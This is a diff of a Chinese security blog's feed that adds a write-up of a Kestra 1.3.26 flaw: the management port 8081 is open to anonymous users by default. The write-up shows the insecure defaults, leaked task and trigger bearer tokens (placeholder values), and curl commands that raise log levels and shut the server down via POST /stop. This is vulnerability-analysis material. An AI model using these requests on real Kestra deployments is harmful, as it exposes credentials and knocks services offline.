@@ -3,15 +3,7 @@
     <id>https://blog.wxl.pw</id>
     <title>娃娃团队 • Posts by &#34;漏洞分析&#34; tag</title>
     <link href="https://blog.wxl.pw" />
-    <updated>2026-12-28T20:40:12.000Z</updated>
-    <category term="Cacti" />
-    <category term="nginx" />
-    <category term="PHP-FPM" />
-    <category term="授权绕过" />
-    <category term="漏洞分析" />
-    <category term="RCE" />
-    <category term="漏洞复现" />
-    <category term="沙箱逃逸" />
+    <updated>2026-12-29T22:53:46.000Z</updated>
     <category term="重置" />
     <category term="Adminer" />
     <category term="PostgreSQL" />
@@ -19,13 +11,17 @@
     <category term="libpq" />
     <category term="OpenSSL" />
     <category term="NUL byte" />
+    <category term="RCE" />
+    <category term="漏洞复现" />
     <category term="CVE-2026-159651" />
     <category term="anacron" />
     <category term="供应链后门" />
     <category term="恶意代码分析" />
+    <category term="漏洞分析" />
     <category term="CVE-2026-133554" />
     <category term="Ash" />
     <category term="Elixir" />
+    <category term="授权绕过" />
     <category term="CVE-2026-143665" />
     <category term="Linux内核" />
     <category term="BLKSECDISCARD" />
@@ -35,10 +31,17 @@
     <category term="BlueZ" />
     <category term="SDP" />
     <category term="堆越界" />
+    <category term="Cacti" />
+    <category term="nginx" />
+    <category term="PHP-FPM" />
     <category term="CVE-2026-160227" />
     <category term="CodeFever" />
     <category term="TOTP" />
     <category term="session" />
+    <category term="CVE-2026-161349" />
+    <category term="Cua" />
+    <category term="OCI" />
+    <category term="沙箱逃逸" />
     <category term="CVE-2026-145930" />
     <category term="kTLS" />
     <category term="page-cache" />
@@ -70,16 +73,20 @@
     <category term="Kamailio" />
     <category term="栈溢出" />
     <category term="SIP" />
+    <category term="CVE-2026-73246" />
+    <category term="Kestra" />
+    <category term="Micronaut" />
+    <category term="管理端口" />
     <category term="CVE-2026-160222" />
     <category term="kotori" />
     <category term="InfluxDB" />
-    <category term="n8n" />
-    <category term="Node.js" />
-    <category term="isolated-vm" />
     <category term="CVE-2026-160951" />
     <category term="Memos" />
     <category term="CEL" />
     <category term="SQLite" />
+    <category term="n8n" />
+    <category term="Node.js" />
+    <category term="isolated-vm" />
     <category term="CVE-2026-75585" />
     <category term="NASA CryptoLib" />
     <category term="base64" />
@@ -88,11 +95,19 @@
     <category term="CVE-2026-142748" />
     <category term="IIS" />
     <category term="ASP.NET" />
+    <category term="NetBird" />
+    <category term="Linux" />
     <category term="TLS 1.3" />
     <category term="CVE-2026-141128" />
     <category term="事件驱动" />
-    <category term="NetBird" />
-    <category term="Linux" />
+    <category term="CVE-2026-161188" />
+    <category term="Nginx UI" />
+    <category term="cosy" />
+    <category term="node-forge" />
+    <category term="X.509" />
+    <category term="证书校验" />
+    <category term="CVE-2026-161164" />
+    <category term="JavaScript" />
     <category term="CVE-2026-143945" />
     <category term="V8" />
     <category term="UAF" />
@@ -141,6 +156,160 @@
     <category term="网络" />
     <category term="重装" />
     <category term="线路" />
+    <entry>
+        <id>https://blog.wxl.pw/2026/12/29/kestra-1326-management-endpoint-anonymous-worker/</id>
+        <title>Kestra 1.3.26 的 8081 管理口：匿名读任务凭据，还能把服务停掉</title>
+        <link rel="alternate" href="https://blog.wxl.pw/2026/12/29/kestra-1326-management-endpoint-anonymous-worker/"/>
+        <content type="html">&lt;h2 id=&#34;8080-回了-4018081-回了-200&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#8080-回了-4018081-回了-200&#34;&gt;#&lt;/a&gt; 8080 回了 401，8081 回了 200&lt;/h2&gt;
+&lt;p&gt;Kestra 的 standalone 进程开两个 HTTP 端口：8080 是 API，8081 是管理端点。按文档加上  &lt;code&gt;kestra.server.basic-auth&lt;/code&gt;  之后，匿名访问 8080 的  &lt;code&gt;/api/v1/main/flows&lt;/code&gt;  收到 401。同一个进程里，匿名访问 8081 的  &lt;code&gt;/worker&lt;/code&gt;  返回 200，响应体里是正在跑的任务，连同它的请求头一起。&lt;/p&gt;
+&lt;figure class=&#34;highlight json&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;10&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;11&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;12&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;13&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;14&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;15&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;16&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;17&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;18&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &lt;span class=&#34;attr&#34;&gt;&amp;quot;runningCount&amp;quot;&lt;/span&gt;: &lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &lt;span class=&#34;attr&#34;&gt;&amp;quot;runnings&amp;quot;&lt;/span&gt;: [&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;      &lt;span class=&#34;attr&#34;&gt;&amp;quot;type&amp;quot;&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;quot;task&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;      &lt;span class=&#34;attr&#34;&gt;&amp;quot;taskRun&amp;quot;&lt;/span&gt;: &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        &lt;span class=&#34;attr&#34;&gt;&amp;quot;namespace&amp;quot;&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;quot;security.validation&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        &lt;span class=&#34;attr&#34;&gt;&amp;quot;flowId&amp;quot;&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;quot;worker_endpoint_disclosure&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        &lt;span class=&#34;attr&#34;&gt;&amp;quot;taskId&amp;quot;&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;quot;long_running_with_secret&amp;quot;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;      &amp;#125;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;      &lt;span class=&#34;attr&#34;&gt;&amp;quot;task&amp;quot;&lt;/span&gt;: &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        &lt;span class=&#34;attr&#34;&gt;&amp;quot;type&amp;quot;&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;quot;io.kestra.plugin.core.http.Request&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        &lt;span class=&#34;attr&#34;&gt;&amp;quot;uri&amp;quot;&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;quot;http://127.0.0.1:9999/slow&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        &lt;span class=&#34;attr&#34;&gt;&amp;quot;headers&amp;quot;&lt;/span&gt;: &lt;span class=&#34;string&#34;&gt;&amp;quot;&amp;#123;\&amp;quot;Authorization\&amp;quot;:\&amp;quot;Bearer SAMPLE-TASK-SECRET-91c04d\&amp;quot;,\&amp;quot;X-Api-Key\&amp;quot;:\&amp;quot;***\&amp;quot;&amp;#125;&amp;quot;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;      &amp;#125;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &amp;#125;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  ]&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;公告里举的例子是 shell 任务，泄露的是任务配置里的  &lt;code&gt;env&lt;/code&gt; 。换成 http.Request 这类插件，泄露的就是请求的  &lt;code&gt;headers&lt;/code&gt; 、目标 URL 和插件属性；如果任务里写的是数据库连接串、云厂商的 access key，或者把令牌放在自定义属性里，同样会一字不差地出现在回包里。只要任务在跑，这些字段就在  &lt;code&gt;/worker&lt;/code&gt;  的  &lt;code&gt;runnings[].task&lt;/code&gt;  里。&lt;/p&gt;
+&lt;a id=&#34;more&#34;&gt;&lt;/a&gt;
+&lt;h2 id=&#34;默认配置里的三行&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#默认配置里的三行&#34;&gt;#&lt;/a&gt; 默认配置里的三行&lt;/h2&gt;
+&lt;p&gt;1.3.26 的  &lt;code&gt;cli/src/main/resources/application.yml&lt;/code&gt;  把管理端口整个打开：&lt;/p&gt;
+&lt;figure class=&#34;highlight yaml&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;10&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;11&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;attr&#34;&gt;endpoints:&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &lt;span class=&#34;attr&#34;&gt;all:&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;port:&lt;/span&gt; &lt;span class=&#34;number&#34;&gt;8081&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;enabled:&lt;/span&gt; &lt;span class=&#34;literal&#34;&gt;true&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;sensitive:&lt;/span&gt; &lt;span class=&#34;literal&#34;&gt;false&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &lt;span class=&#34;attr&#34;&gt;health:&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;details-visible:&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;ANONYMOUS&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &lt;span class=&#34;attr&#34;&gt;loggers:&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;write-sensitive:&lt;/span&gt; &lt;span class=&#34;literal&#34;&gt;false&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &lt;span class=&#34;attr&#34;&gt;env:&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;enabled:&lt;/span&gt; &lt;span class=&#34;literal&#34;&gt;true&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;enabled: true&lt;/code&gt;  打开全部端点， &lt;code&gt;sensitive: false&lt;/code&gt;  把它们都标成不需要认证。 &lt;code&gt;health.details-visible: ANONYMOUS&lt;/code&gt;  让  &lt;code&gt;/health&lt;/code&gt;  对匿名返回详细内容； &lt;code&gt;loggers.write-sensitive: false&lt;/code&gt;  把修改日志级别的写接口也放开了。&lt;/p&gt;
+&lt;p&gt;两个端点类里也各写了一笔：&lt;/p&gt;
+&lt;figure class=&#34;highlight java&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;meta&#34;&gt;@Endpoint(id = &amp;quot;worker&amp;quot;, defaultSensitive = false)&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;public&lt;/span&gt; &lt;span class=&#34;class&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;class&lt;/span&gt; &lt;span class=&#34;title&#34;&gt;WorkerEndpoint&lt;/span&gt; &lt;/span&gt;&amp;#123; &lt;span class=&#34;comment&#34;&gt;/* ... */&lt;/span&gt; &amp;#125;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;meta&#34;&gt;@Endpoint(id = &amp;quot;scheduler&amp;quot;, defaultSensitive = false)&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;public&lt;/span&gt; &lt;span class=&#34;class&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;class&lt;/span&gt; &lt;span class=&#34;title&#34;&gt;SchedulerEndpoint&lt;/span&gt; &lt;/span&gt;&amp;#123; &lt;span class=&#34;comment&#34;&gt;/* ... */&lt;/span&gt; &amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;Micronaut 的  &lt;code&gt;@Endpoint&lt;/code&gt;  默认  &lt;code&gt;sensitive = true&lt;/code&gt; ，这两处显式关掉了。管理端口的过滤链和 8080 的  &lt;code&gt;kestra.server.basic-auth&lt;/code&gt;  完全独立，要让 8081 也要凭据，得另外配  &lt;code&gt;endpoints.all.basic-auth&lt;/code&gt; 。&lt;/p&gt;
+&lt;h2 id=&#34;匿名能走完的-12-个端点&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#匿名能走完的-12-个端点&#34;&gt;#&lt;/a&gt; 匿名能走完的 12 个端点&lt;/h2&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798584324126-m5qvs-k7_fig1_surface.png?v=4&#34; alt=&#34;管理口默认暴露面&#34; /&gt;&lt;/p&gt;
+&lt;p&gt;一次完整探测的返回，1.3.26 默认配置，全部匿名：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;10&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;11&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;12&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;GET  /worker                      200     32 B&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET  /scheduler                   200     39 B&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET  /env                         200  11675 B&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET  /health                      200    409 B&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET  /loggers                     200  57430 B&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET  /threaddump                  200 120796 B&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET  /routes                      200 102700 B&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET  /info                        200    620 B&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET  /metrics                     200   2466 B&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;POST /loggers/io.kestra.worker    200      0 B&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;POST /refresh                     200    125 B&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;POST /stop                        200     37 B&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;没有任务在跑的时候， &lt;code&gt;/worker&lt;/code&gt;  的 32 字节是  &lt;code&gt;&amp;#123;&amp;quot;runningCount&amp;quot;:0,&amp;quot;runnings&amp;quot;:[]&amp;#125;&lt;/code&gt; ；有任务在跑，才知道里面装的是什么。&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;/scheduler&lt;/code&gt;  在挂了一个 http 触发器之后，返回的是触发器的完整配置：&lt;/p&gt;
+&lt;figure class=&#34;highlight json&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&amp;#123;&lt;span class=&#34;attr&#34;&gt;&amp;quot;schedulableCount&amp;quot;&lt;/span&gt;:&lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;schedulable&amp;quot;&lt;/span&gt;:[&amp;#123;&lt;span class=&#34;attr&#34;&gt;&amp;quot;flowId&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;scheduler_leak&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;namespace&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;security.validation&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;revision&amp;quot;&lt;/span&gt;:&lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;trigger&amp;quot;&lt;/span&gt;:&amp;#123;&lt;span class=&#34;attr&#34;&gt;&amp;quot;id&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;poll&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;type&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;io.kestra.plugin.core.http.Trigger&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;interval&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;PT30S&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;uri&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;http://127.0.0.1:9999/trigger&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;headers&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;&amp;#123;\&amp;quot;Authorization\&amp;quot;:\&amp;quot;Bearer TRIGGER-SECRET-91c04d\&amp;quot;&amp;#125;&amp;quot;&lt;/span&gt;&amp;#125;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;next&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;2026-12-30T06:34:59+08:00&amp;quot;&lt;/span&gt;&amp;#125;]&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;/loggers&lt;/code&gt;  的 GET 返回 57 KB 的 logger 级别表；接着匿名 POST 一下：&lt;/p&gt;
+&lt;figure class=&#34;highlight bash&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;curl -s -o /dev/null -w &lt;span class=&#34;string&#34;&gt;&amp;#x27;%&amp;#123;http_code&amp;#125;\n&amp;#x27;&lt;/span&gt; -X POST \&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &lt;span class=&#34;string&#34;&gt;&amp;#x27;http://127.0.0.1:8081/loggers/io.kestra.worker?level=TRACE&amp;#x27;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;curl -s http://127.0.0.1:8081/loggers/io.kestra.worker&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;# &amp;#123;&amp;quot;configuredLevel&amp;quot;:&amp;quot;TRACE&amp;quot;,&amp;quot;effectiveLevel&amp;quot;:&amp;quot;TRACE&amp;quot;&amp;#125;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;运行中的日志级别真的被改了，读回来是 TRACE。 &lt;code&gt;POST /stop&lt;/code&gt;  更直接：&lt;/p&gt;
+&lt;figure class=&#34;highlight bash&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;curl -s -X POST http://127.0.0.1:8081/stop&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;# &amp;#123;&amp;quot;message&amp;quot;:&amp;quot;Server shutdown started&amp;quot;&amp;#125;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;后面控制台跟着三行：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;WARN  command-shutdown io.kestra.cli.AbstractCommand Shutdown signal received. Initiating graceful shutdown.&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;INFO  command-shutdown i.kestra.core.contexts.KestraContext Kestra server - Shutdown initiated&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;INFO  command-shutdown i.kestra.core.contexts.KestraContext Kestra server - Shutdown completed&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;/health&lt;/code&gt;  的 details 带 JDBC 地址和数据库版本：&lt;/p&gt;
+&lt;figure class=&#34;highlight json&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&amp;#123;&lt;span class=&#34;attr&#34;&gt;&amp;quot;name&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;kestra&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;status&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;UP&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;details&amp;quot;&lt;/span&gt;:&amp;#123;&lt;span class=&#34;attr&#34;&gt;&amp;quot;gracefulShutdown&amp;quot;&lt;/span&gt;:&amp;#123;&lt;span class=&#34;attr&#34;&gt;&amp;quot;name&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;kestra&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;status&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;UP&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;details&amp;quot;&lt;/span&gt;:&amp;#123;&lt;span class=&#34;attr&#34;&gt;&amp;quot;activeTasks&amp;quot;&lt;/span&gt;:&lt;span class=&#34;number&#34;&gt;0&lt;/span&gt;&amp;#125;&amp;#125;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;jdbc&amp;quot;&lt;/span&gt;:&amp;#123;&lt;span class=&#34;attr&#34;&gt;&amp;quot;jdbc:h2:file:/var/lib/kestra/data/database&amp;quot;&lt;/span&gt;:&amp;#123;&lt;span class=&#34;attr&#34;&gt;&amp;quot;details&amp;quot;&lt;/span&gt;:&amp;#123;&lt;span class=&#34;attr&#34;&gt;&amp;quot;database&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;H2&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;version&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;2.4.240 (2025-09-22)&amp;quot;&lt;/span&gt;&amp;#125;&amp;#125;&amp;#125;&amp;#125;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
